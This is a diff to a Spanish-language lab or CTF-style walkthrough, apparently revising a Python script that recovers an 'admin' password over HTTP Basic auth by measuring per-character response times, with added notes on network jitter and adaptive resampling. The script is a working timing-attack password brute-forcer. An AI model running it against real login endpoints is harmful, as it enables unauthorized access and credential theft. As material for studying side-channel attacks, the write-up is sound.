@@ -19,9 +19,15 @@ Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 > `sock.connect()`. La clave es una `requests.Session()` con keep-alive: reusa **una sola**
 > conexión TCP para los miles de requests. Eso lo acelera ~10x y de paso elimina los cuelgues.
 >
-> Además: el minimo de pocas muestras (el ruido de red solo suma atraso, nunca resta) y un
-> `timeout` para descartar cualquier request puntual que no responda sin frenar todo. La señal
-> es clarísima (el carácter correcto tarda ~5x más), así que con 5 muestras alcanza y sobra.
+> **Ojo con esto**: una vez sacado el ruido de reconectar TCP, se vio que el "salto" grande que
+> parecía haber entre el carácter correcto y el resto (13ms vs 2.7ms) **era ese mismo ruido de
+> conexión**, no la señal real. El enunciado lo dice: el loop extra lo hace "ligeramente" más
+> lento — la señal real es chica (fracciones de ms) y queda tapada por el jitter normal de red.
+> Con pocas muestras (5) el resultado sale, pero puede estar mal (nos pasó: dio una password que
+> el server rechazó). La solución: medir barato primero y, **solo cuando el resultado quede
+> ambiguo** (el candidato ganador no se despega claramente del segundo), repetir la medición con
+> muchas más muestras pero nada más que sobre los 5 candidatos más prometedores — así no hay que
+> gastar miles de requests de más en las posiciones donde la señal ya es clara.
 
 ### Crear el script
 
@@ -31,15 +37,17 @@ import requests
 import string
 
 URL = "http://10.168.192.7:7138"
-REPEATS = 5                 # muestras por caracter (la señal es ~5x, con pocas basta)
-TIMEOUT = (3, 5)            # (connect, read) segundos
+BASE_REPEATS = 25     # primera pasada, barata, sobre los 62 caracteres
+REFINE_REPEATS = 150  # segunda pasada, solo si hay ambiguedad, sobre 5 candidatos
+MARGIN = 1.15         # si top1 < top2 * MARGIN, se considera ambiguo
+TIMEOUT = (3, 5)      # (connect, read) segundos
 CHARS = string.ascii_lowercase + string.ascii_uppercase + string.digits
 
 session = requests.Session()  # keep-alive: reusa UNA conexion TCP para todo (10x mas rapido)
 
-def best_time(password: str):
+def sample(password: str, repeats: int):
     best = None
-    for _ in range(REPEATS):
+    for _ in range(repeats):
         try:
             r = session.get(URL, auth=("admin", password), timeout=TIMEOUT)
         except requests.exceptions.RequestException:
@@ -51,25 +59,61 @@ def best_time(password: str):
             best = t
     return best, None
 
+def measure_all(password: str, repeats: int):
+    scores = []
+    for c in CHARS:
+        t, r = sample(password + c, repeats)
+        if r is not None:
+            return None, password + c
+        if t is not None:
+            scores.append((t, c))
+    return scores, None
+
 def main():
     password = ""
-    while len(password) < 12:
-        scores = []
-        for c in CHARS:
-            t, r = best_time(password + c)
-            if r is not None:
-                print(password + c)
-                return
-            if t is not None:
-                scores.append((t, c))
 
+    # Warmup: saca el connection start lento de la primera request de la sesion
+    for _ in range(10):
+        try:
+            session.get(URL, auth=("admin", "x"), timeout=TIMEOUT)
+        except requests.exceptions.RequestException:
+            pass
+
+    while len(password) < 12:
+        scores, found = measure_all(password, BASE_REPEATS)
+        if found:
+            print(found)
+            return
         if not scores:
             continue  # toda la posicion fallo: reintentar sin avanzar
 
         scores.sort(reverse=True)
-        password += scores[0][1]
-        top = ", ".join(f"{c!r}:{t*1000:.1f}ms" for t, c in scores[:3])
-        print(f"[{len(password):02d}/12] password={password}  top=[{top}]")
+        top1_t, top1_c = scores[0]
+        top2_t = scores[1][0] if len(scores) > 1 else 0
+        ambiguous = top2_t > 0 and top1_t < top2_t * MARGIN
+
+        if ambiguous:
+            # Refinar solo los 5 candidatos mas prometedores con muchas mas muestras
+            candidates = [c for _, c in scores[:5]]
+            refined = []
+            for c in candidates:
+                t, r = sample(password + c, REFINE_REPEATS)
+                if r is not None:
+                    print(password + c)
+                    return
+                if t is not None:
+                    refined.append((t, c))
+            refined.sort(reverse=True)
+            best_c = refined[0][1]
+            detail = ", ".join(f"{c!r}:{t*1000:.2f}ms" for t, c in refined[:3])
+            tag = "refinado"
+        else:
+            best_c = top1_c
+            detail = ", ".join(f"{c!r}:{t*1000:.2f}ms" for t, c in scores[:3])
+            tag = "directo"
+
+        password += best_c
+        print(f"[{len(password):02d}/12] password={password}  ({tag}) top=[{detail}]")
 
     print(password)
 
@@ -80,9 +124,10 @@ EOF
 
 ### Correrlo
 
-Con keep-alive son ~5 x 62 x 12 ≈ 3700 requests sobre una sola conexión, debería tardar
-menos de un minuto. El "top" de cada paso muestra el ganador vs los siguientes para confirmar
-que la señal es clara:
+Las posiciones con señal clara se resuelven con 25 muestras (barato). Las ambiguas gastan 150
+muestras pero solo en 5 candidatos, no en los 62 — así el costo total se mantiene bajo aunque
+haya varias posiciones dudosas. Mirá la etiqueta `(directo)` vs `(refinado)` en cada línea para
+saber si tuvo que reforzar la medición:
 
 ```bash
 python3 /tmp/timing.py
